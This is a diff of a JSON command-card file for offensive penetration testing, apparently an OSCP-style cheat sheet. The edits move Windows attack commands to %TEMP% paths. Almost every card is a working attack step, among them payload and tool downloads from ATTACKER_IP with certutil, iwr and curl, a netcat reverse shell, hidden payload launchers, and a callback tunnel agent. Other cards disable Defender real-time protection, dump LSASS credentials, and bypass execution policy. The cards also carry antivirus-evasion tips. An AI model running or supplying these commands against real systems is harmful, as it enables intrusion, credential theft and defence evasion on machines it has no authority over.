+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\PowerView.ps1 %TEMP%\\PowerView.ps1\"",
     "explanation": "Pull it over the RDP share",
     "section": "LOAD",
     "route": "RDP"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PowerView.ps1 C:\\Windows\\Temp\\PowerView.ps1",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/PowerView.ps1 %TEMP%\\PowerView.ps1\"",
     "explanation": "Over HTTP instead",
     "section": "LOAD",
     "route": "RDP",
@@ -21999,7 +21950,7 @@
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\PowerView.ps1 (echo OK) else (echo MISSING)\"",
+    "cmd": "cmd /c \"if exist %TEMP%\\PowerView.ps1 (echo OK) else (echo MISSING)\"",
     "explanation": "MISSING = the copy failed or Defender ate it",
     "section": "LOAD",
     "route": "RDP"
@@ -22011,7 +21962,7 @@
     "route": "RDP"
    },
    {
-    "cmd": ". C:\\Windows\\Temp\\PowerView.ps1",
+    "cmd": ". $env:TEMP\\PowerView.ps1",
     "explanation": "Dot-source it, then run the queries",
     "section": "LOAD",
     "route": "RDP"
@@ -24745,11 +24696,11 @@
   "description": "Certutil, PowerShell, and SMB are the most reliable for Windows. Have all three ready.",
   "commands": [
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/tool.exe C:\\Windows\\Temp\\tool.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/tool.exe %TEMP%\\tool.exe\"",
     "explanation": "Runs on the TARGET. certutil, present on effectively every Windows version — the most portable option"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/tool.exe -OutFile C:\\Windows\\Temp\\tool.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/tool.exe -OutFile %TEMP%\\tool.exe\"",
     "explanation": "Runs on the TARGET. Invoke-WebRequest. -OutFile is required, or the response goes to the console instead of to disk"
    },
    {
@@ -24757,7 +24708,7 @@
     "explanation": "Runs on KALI. Start the SMB server in the directory holding your tools"
    },
    {
-    "cmd": "copy \\\\ATTACKER_IP\\share\\tool.exe C:\\Windows\\Temp\\",
+    "cmd": "cmd /c \"copy \\\\ATTACKER_IP\\share\\tool.exe %TEMP%\\tool.exe\"",
     "explanation": "Runs on the TARGET. Copy in from that share — the fastest and most reliable method when 445 outbound is allowed"
    }
   ],
@@ -24810,7 +24761,7 @@
     "explanation": "Runs on KALI. The authenticated form of the SMB server, which Windows 10 and later require"
    },
    {
-    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\share /user:test test && copy \\\\ATTACKER_IP\\share\\tool.exe C:\\Windows\\Temp\\\"",
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\share /user:test test && copy \\\\ATTACKER_IP\\share\\tool.exe %TEMP%\\tool.exe\"",
     "explanation": "Runs on the TARGET. Authenticate to the share first, then copy. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    },
    {
@@ -24822,20 +24773,20 @@
     "explanation": "Runs on the TARGET. WebClient, which works on PowerShell versions too old to have Invoke-WebRequest"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\nc.exe C:\\Windows\\Temp\\nc.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\nc.exe %TEMP%\\nc.exe\"",
     "explanation": "Runs on the TARGET, inside an RDP session. Copy netcat in from the ~/evil drive share",
     "note": "\\\\tsclient only exists inside an RDP session with drive redirection enabled, and only for the directory you shared."
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\winpeas.exe C:\\Windows\\Temp\\winpeas.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\winpeas.exe %TEMP%\\winpeas.exe\"",
     "explanation": "Runs on the TARGET, inside an RDP session. WinPEAS from the drive share, with no HTTP server needed"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\agent.exe %TEMP%\\agent.exe\"",
     "explanation": "Runs on the TARGET, inside an RDP session. The ligolo agent from the drive share"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\SharpHound.exe C:\\Windows\\Temp\\SharpHound.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\SharpHound.exe %TEMP%\\SharpHound.exe\"",
     "explanation": "Runs on the TARGET, inside an RDP session. SharpHound from the drive share"
    }
   ],
@@ -24856,7 +24807,7 @@
     "explanation": "Runs on the LINUX target. Paste the string, decode it, make it executable"
    },
    {
-    "cmd": "certutil -decode encoded.b64 C:\\Windows\\Temp\\tool.exe",
+    "cmd": "cmd /c \"certutil -decode encoded.b64 %TEMP%\\tool.exe\"",
     "explanation": "Runs on the WINDOWS target, once the base64 text is in a file there. certutil -decode turns it back into the binary"
    }
   ],
@@ -24893,7 +24844,7 @@
   "interpretation": "This is the last-resort method and the direction works either way, which is why it is also useful for getting data out. Its limits are about the terminal, not the network. cmd.exe caps a command line at roughly 8191 characters, so anything beyond a small binary has to be split and appended in chunks, and any layer between you and the target that wraps lines, strips characters or re-encodes text will corrupt the payload silently. That is the failure to anticipate: the decode appears to succeed and you get a file of the wrong size that fails to execute, which is easy to mistake for antivirus. Always check the size against the original before running it. Keep -w0 on the encode so the base64 is one line, and prefer the PowerShell decode over echo for anything beyond trivial. It is slow and fiddly, so use it when nothing else is available rather than as a default.",
   "alternatives": [
    {
-    "cmd": "[IO.File]::WriteAllBytes('C:\\Windows\\Temp\\tool.exe',[Convert]::FromBase64String((Get-Content C:\\Windows\\Temp\\encoded.b64)))",
+    "cmd": "[IO.File]::WriteAllBytes(\"$env:TEMP\\tool.exe\",[Convert]::FromBase64String((Get-Content \"$env:TEMP\\encoded.b64\")))",
     "explanation": "Runs on the WINDOWS target. The PowerShell decode, which handles larger files more comfortably than echo does",
     "note": "Reads the base64 from a file as well, and handles a larger single operation than a pasted command line."
    }
@@ -25393,7 +25344,8 @@
    },
    {
     "cmd": "powershell -c \"Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection $true; Add-MpPreference -ExclusionPath C:\\Windows\\Temp\"",
-    "explanation": "Defender real-time off and C:\\Windows\\Temp excluded, so mimikatz and nc.exe stop vanishing. Tamper Protection on a current build blocks this - then rely on the exclusion path or run tools from the \\\\tsclient share"
+    "explanation": "Defender real-time off and C:\\Windows\\Temp excluded, so mimikatz and nc.exe stop vanishing. Tamper Protection on a current build blocks this - then rely on the exclusion path or run tools from the \\\\tsclient share",
+    "elevated": true
    },
    {
     "cmd": "powershell -c \"Enable-PSRemoting -Force; Set-Item WSMan:\\localhost\\Service\\Auth\\Basic $true; Set-Item WSMan:\\localhost\\Service\\AllowUnencrypted $true\"",
@@ -25682,13 +25634,13 @@
     "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\nc.exe C:\\Windows\\Temp\\nc.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\nc.exe %TEMP%\\nc.exe\"",
     "explanation": "On the box: nc.exe from the shared drive",
     "section": "TRANSFER",
     "route": "RDP"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe %TEMP%\\nc.exe\"",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "TRANSFER",
     "route": "RDP",
@@ -25737,14 +25689,14 @@
   "interpretation": "These are LOLBAS techniques, and their value is that the binaries are already present and often permitted, not that they are undetected — on a fully patched host with Defender enabled, several of them are flagged by name and behaviour. Expect the honest outcome on a lab or older machine and treat them as lab and legacy techniques rather than reliable evasion. The specific traps: -e cmd.exe only exists in some netcat builds, so a plain nc that rejects it needs a different approach; mshta and regsvr32 both require you to host the payload file and both have fiddly quoting that fails silently; and the download step succeeding tells you nothing about whether the payload survived on disk. A successful download followed by no callback almost always means the file was removed, not that the shell command was wrong. Write to a directory you know is writable (C:\\Windows\\Temp is the usual choice) and keep in mind that a hidden launcher only hides the window, not the process.",
   "alternatives": [
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/nc.exe -OutFile %TEMP%\\nc.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
     "route": "RDP",
     "fallback": true
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe %TEMP%\\nc.exe\"",
     "explanation": "nc.exe from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "TRANSFER",
     "route": [
@@ -25754,44 +25706,36 @@
    },
    {
     "section": "TRANSFER",
-    "cmd": "curl http://ATTACKER_IP:8081/nc.exe -o C:\\Windows\\Temp\\nc.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/nc.exe -o %TEMP%\\nc.exe\"",
     "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ]
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/nc.exe -OutFile %TEMP%\\nc.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "section": "TRANSFER",
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file",
-    "cmd": "iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe",
-    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ]
-   },
-   {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\nc.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\nc.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "TRANSFER"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe",
+    "cmd": "cmd /c \"%TEMP%\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
     "explanation": "Run it with sudo rlwrap nc -lvnp 443 waiting on Kali",
     "section": "RUN"
    },
    {
-    "cmd": "start /b C:\\Windows\\Temp\\rev.exe",
+    "cmd": "cmd /c \"start /b %TEMP%\\rev.exe\"",
     "explanation": "Run a payload already on disk without a console window appearing",
     "section": "RUN",
     "fallback": true,
@@ -25802,7 +25746,7 @@
     ]
    },
    {
-    "cmd": "Start-Process C:\\Windows\\Temp\\rev.exe -WindowStyle Hidden",
+    "cmd": "Start-Process $env:TEMP\\rev.exe -WindowStyle Hidden",
     "explanation": "evil-winrm: the same, no window. start /b is cmd-only - in PowerShell start is Start-Process",
     "section": "RUN",
     "route": [
@@ -25833,7 +25777,7 @@
     "section": "RUN",
     "fallback": true,
     "useWhen": "you need rev.exe started hidden from a VBScript",
-    "cmd": "echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0 > C:\\Windows\\Temp\\run.vbs",
+    "cmd": "cmd /c \"echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"%TEMP%\\rev.exe\",0 > %TEMP%\\run.vbs\"",
     "explanation": "cmd: write a one-line VBScript that starts rev.exe with no window",
     "route": [
      "cmd (rev shell)",
@@ -25844,7 +25788,7 @@
     "section": "RUN",
     "fallback": true,
     "useWhen": "you are in evil-winrm (PowerShell)",
-    "cmd": "Set-Content C:\\Windows\\Temp\\run.vbs 'Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0'",
+    "cmd": "Set-Content $env:TEMP\\run.vbs ('Set o=CreateObject(\"Wscript.Shell\"):o.Run \"'+$env:TEMP+'\\rev.exe\",0')",
     "explanation": "evil-winrm / PowerShell: the same file - echo there writes each word on its own line",
     "route": [
      "PowerShell (evil-winrm)"
@@ -25854,7 +25798,7 @@
     "section": "RUN",
     "fallback": true,
     "useWhen": "run.vbs is written",
-    "cmd": "cscript C:\\Windows\\Temp\\run.vbs",
+    "cmd": "cmd /c \"cscript %TEMP%\\run.vbs\"",
     "explanation": "Run it - separate line, no && (PowerShell rejects &)"
    }
   ],
@@ -25969,14 +25913,14 @@
     "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\agent.exe %TEMP%\\agent.exe\"",
     "explanation": "On the box: the agent from the shared drive",
     "section": "UPLOAD",
     "route": "WIN · RDP",
     "env": "windows"
    },
    {
-    "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
+    "cmd": "cmd /c \"certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe %TEMP%\\agent.exe\"",
     "explanation": "Pull it over HTTP instead",
     "section": "UPLOAD",
     "route": "WIN · RDP",
@@ -25985,7 +25929,7 @@
     "env": "windows"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/agent.exe -OutFile %TEMP%\\agent.exe\"",
     "explanation": "The PowerShell form",
     "section": "UPLOAD",
     "route": "WIN · RDP",
@@ -25993,8 +25937,8 @@
     "env": "windows"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\agent.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "WIN · RDP"
    },
@@ -26006,22 +25950,22 @@
     "env": "windows"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
+    "cmd": "cmd /c \"%TEMP%\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert\"",
     "section": "RUN",
     "route": "WIN · RDP",
     "explanation": "Run it in its own cmd window. -ignore-cert because the proxy certificate is self-signed",
     "env": "windows"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/agent.exe -OutFile %TEMP%\\agent.exe\"",
     "section": "UPLOAD",
     "route": "WIN · PowerShell rev shell",
     "explanation": "Pull the agent from your HTTP server",
     "env": "windows"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\agent.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "WIN · PowerShell rev shell"
    },
@@ -26033,7 +25977,7 @@
     "env": "windows"
    },
    {
-    "cmd": "Start-Process -FilePath C:\\Windows\\Temp\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
+    "cmd": "Start-Process -FilePath $env:TEMP\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
     "section": "RUN",
     "route": "WIN · PowerShell rev shell",
     "explanation": "Start it backgrounded, so the shell you are in does not hang",
@@ -26047,14 +25991,14 @@
     "env": "windows"
    },
    {
-    "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
+    "cmd": "cmd /c \"certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe %TEMP%\\agent.exe\"",
     "explanation": "Pull the agent from ~/evil (http.server 8081 above)",
     "section": "UPLOAD",
     "route": "WIN · cmd rev shell",
     "env": "windows"
    },
    {
-    "cmd": "curl http://ATTACKER_IP:8081/agent.exe -o C:\\Windows\\Temp\\agent.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/agent.exe -o %TEMP%\\agent.exe\"",
     "explanation": "curl.exe ships with Windows 10+; in cmd it is the real curl, so -o",
     "section": "UPLOAD",
     "route": "WIN · cmd rev shell",
@@ -26062,7 +26006,7 @@
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
+    "cmd": "cmd /c \"if exist %TEMP%\\agent.exe (echo OK) else (echo MISSING)\"",
     "explanation": "MISSING = the download failed or Defender ate it",
     "section": "RUN",
     "route": "WIN · cmd rev shell"
@@ -26075,7 +26019,7 @@
     "env": "windows"
    },
    {
-    "cmd": "start /b C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
+    "cmd": "cmd /c \"start /b %TEMP%\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert\"",
     "explanation": "start /b runs it in the background: a foreground agent takes the reverse shell with it and you lose the prompt until it dies",
     "section": "RUN",
     "route": "WIN · cmd rev shell",
@@ -26088,24 +26032,32 @@
     "explanation": "Connect. For the upload fallback, cd ~/evil first and add -S to go over 5986"
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/agent.exe -OutFile %TEMP%\\agent.exe\"",
     "section": "UPLOAD",
     "route": "WIN · evil-winrm",
     "explanation": "At the prompt: pull the agent from your HTTP server. More reliable than evil-winrm's own upload",
     "env": "windows"
    },
    {
-    "cmd": "upload agent.exe C:/Windows/Temp/agent.exe",
     "section": "UPLOAD",
     "route": "WIN · evil-winrm",
     "fallback": true,
     "useWhen": "no HTTP route back to Kali",
-    "explanation": "Reconnect with -S, then evil-winrm's own upload. Forward slashes in the destination",
+    "cmd": "cmd /c \"echo %TEMP%\"",
+    "explanation": "Your real Temp path - the evil-winrm upload / download below needs it with forward slashes"
+   },
+   {
+    "cmd": "upload agent.exe C:/Users/<USER>/AppData/Local/Temp/agent.exe",
+    "section": "UPLOAD",
+    "route": "WIN · evil-winrm",
+    "fallback": true,
+    "useWhen": "no HTTP route back to Kali",
+    "explanation": "Reconnect with -S, then evil-winrm's own upload. Forward slashes in the destination. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
     "note": "Can fail on large files with 'Could not decrypt NTLM message' - use the iwr line above when it does."
    },
    {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\agent.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "WIN · evil-winrm"
    },
@@ -26117,7 +26069,7 @@
     "env": "windows"
    },
    {
-    "cmd": "Start-Process -FilePath C:\\Windows\\Temp\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
+    "cmd": "Start-Process -FilePath $env:TEMP\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
     "section": "RUN",
     "route": "WIN · evil-winrm",
     "explanation": "Start it backgrounded - running it in the foreground hangs the WinRM shell",
@@ -27395,12 +27347,12 @@
   ],
   "alternatives": [
    {
-    "cmd": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\\Windows\\Temp\\lsass.dmp full",
+    "cmd": "cmd /c \"powershell -c rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id %TEMP%\\lsass.dmp full\"",
     "explanation": "[WIN] Dump LSASS with a signed DLL that ships with Windows, so nothing has to be uploaded. Then exfiltrate the .dmp and parse it offline",
     "note": "The comma placement after comsvcs.dll is part of the syntax. Needs SYSTEM in practice, Defender watches LSASS handle opens closely, and the dump file is large — delete it afterwards."
    },
    {
-    "cmd": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+    "cmd": "cmd /c \"procdump.exe -accepteula -ma lsass.exe %TEMP%\\lsass.dmp\"",
     "explanation": "[WIN] Procdump from Sysinternals: signed, often tolerated by AV, writes the same kind of dump for offline parsing",
     "note": "Must be transferred to the target first; it is not in Kali's windows-resources. -accepteula avoids the licence prompt hanging."
    },
@@ -27619,7 +27571,7 @@
   "description": "Legitimate Windows binaries that can download files, execute code, or bypass restrictions. No need to upload tools — these are already on the target.",
   "commands": [
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/payload.exe C:\\Windows\\Temp\\payload.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/payload.exe %TEMP%\\payload.exe\"",
     "explanation": "certutil as a downloader. Present on every Windows version, which is why it is the first thing to try"
    },
    {
@@ -27671,7 +27623,7 @@
     "note": "Needs outbound HTTP from the target to your server, which a proxy or egress filter may not allow."
    },
    {
-    "cmd": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\InstallUtil.exe /logfile= /LogToConsole=false /U C:\\Windows\\Temp\\payload.exe",
+    "cmd": "cmd /c \"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\InstallUtil.exe /logfile= /LogToConsole=false /U %TEMP%\\payload.exe\"",
     "explanation": "InstallUtil running a .NET assembly through the installer uninstall path",
     "note": "The hardcoded Framework64 v4.0.30319 path does not exist on every host — check the directory before relying on it."
    }
@@ -27818,7 +27770,7 @@
   "description": "Running inside a legitimate process helps avoid detection. On the OSCP, this is mainly useful with Meterpreter on your one allowed machine.",
   "commands": [
    {
-    "cmd": "powershell -ep bypass -c \"[System.Reflection.Assembly]::Load([System.IO.File]::ReadAllBytes('C:\\Windows\\Temp\\tool.exe')).EntryPoint.Invoke($null,@())\"",
+    "cmd": "cmd /c \"powershell -ep bypass -c [System.Reflection.Assembly]::Load([System.IO.File]::ReadAllBytes('%TEMP%\\tool.exe')).EntryPoint.Invoke($null,@())\"",
     "explanation": "Load a .NET assembly into the running PowerShell process and call its entry point — no new process is created"
    }
   ],
@@ -29628,12 +29580,12 @@
   ],
   "alternatives": [
    {
-    "cmd": "upload '<FILE>' C:/Windows/Temp/'<FILE>'",
-    "explanation": "Inside the session: upload a file from the directory you started evil-winrm in (forward slashes in the remote path). The WinPEAS card has the real lines"
+    "cmd": "upload '<FILE>' C:/Users/<USER>/AppData/Local/Temp/'<FILE>'",
+    "explanation": "Inside the session: upload a file from the directory you started evil-winrm in (forward slashes in the remote path). The WinPEAS card has the real lines. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes."
    },
    {
-    "cmd": "download C:/Windows/Temp/sam.bak ./sam.bak",
-    "explanation": "Inside the session: download"
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam.bak ./sam.bak",
+    "explanation": "Inside the session: download. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes."
    },
    {
     "cmd": "menu",
